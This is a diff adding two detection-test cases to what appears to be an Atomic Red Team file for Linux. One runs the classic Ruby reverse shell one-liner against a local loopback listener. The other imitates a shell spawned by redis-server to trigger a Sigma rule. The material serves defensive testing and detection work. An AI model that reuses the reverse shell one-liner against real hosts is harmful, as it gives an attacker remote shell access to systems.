@@ -297,3 +297,57 @@ atomic_tests:
     command: sudo emacs -Q -nw --eval '(term "/bin/sh &")'
     name: sh
     elevation_required: true
+- name: Ruby Reverse Shell To A Local Listener
+  auto_generated_guid: 978328c8-61af-4e98-8f81-6adb6dac183d
+  description: |
+    Starts a short-lived listener on the loopback interface with Ruby, then connects back to it with the classic Ruby reverse shell one-liner
+    ("ruby -rsocket -e 'c=TCPSocket.open(...);exec "/bin/sh","-i",:in=>c,:out=>c,:err=>c'"). The listener sends the command "id" followed by "exit" to
+    the shell and prints the output, then everything terminates by itself. All traffic stays on 127.0.0.1.
+    The listener binds an OS-assigned ephemeral port (port 0) and passes it to the client through a private temporary file, so no fixed port can be
+    claimed by another local process before the shell connects.
+  supported_platforms:
+  - linux
+  dependency_executor_name: sh
+  dependencies:
+  - description: |
+      ruby must be installed
+    prereq_command: |
+      command -v ruby >/dev/null
+    get_prereq_command: |
+      (apt-get install -y ruby || dnf install -y ruby || yum install -y ruby || zypper --non-interactive install ruby || apk add ruby) 2>/dev/null
+  executor:
+    name: sh
+    elevation_required: false
+    command: |
+      portfile="$(mktemp)"
+      timeout 15 ruby -rsocket -e 's=TCPServer.new("127.0.0.1",0);File.write(ARGV[0],s.addr[1].to_s);c=s.accept;c.puts "id";c.puts "exit";puts c.read' "$portfile" &
+      sleep 2
+      timeout 10 ruby -rsocket -e 'c=TCPSocket.open("127.0.0.1",File.read(ARGV[0]).to_i);exec "/bin/sh","-i",:in=>c,:out=>c,:err=>c' "$portfile"
+      wait
+      rm -f "$portfile"
+    cleanup_command: |
+      # The listener and the shell end by themselves (bounded by timeout) and the port file is removed by the command
+      true
+- name: Shell Spawned By A Process Named redis-server
+  auto_generated_guid: 71f2becd-409d-44b8-bc1f-35144513ccff
+  description: |
+    Copies bash to a file named redis-server and uses that copy as the parent of a child shell (`/bin/sh -c id`), the process tree left by a Redis server abused
+    through the replication/module "system.exec" attack (CVE-2022-0543 and rogue-module exploitation). No Redis server is started and nothing is exploited.
+    A trailing `true` keeps bash from replacing itself with the child, so the parent/child pair is visible.
+    Exercises the Sigma rule "Suspicious Child Process Of Redis Server" (proc_creation_lnx_redis_susp_child_process.yml).
+  supported_platforms:
+  - linux
+  input_arguments:
+    stub_dir:
+      description: Directory that receives the renamed copy of bash
+      type: path
+      default: /tmp/atomic-red-team-redis-parent
+  executor:
+    name: sh
+    elevation_required: false
+    command: |
+      mkdir -m 700 "#{stub_dir}" || exit 1
+      cp -L /bin/bash "#{stub_dir}/redis-server"
+      "#{stub_dir}/redis-server" -c "/bin/sh -c id; true"
+    cleanup_command: |
+      if [ -d "#{stub_dir}" ] && [ ! -L "#{stub_dir}" ] && [ -O "#{stub_dir}" ]; then rm -rf "#{stub_dir}"; fi
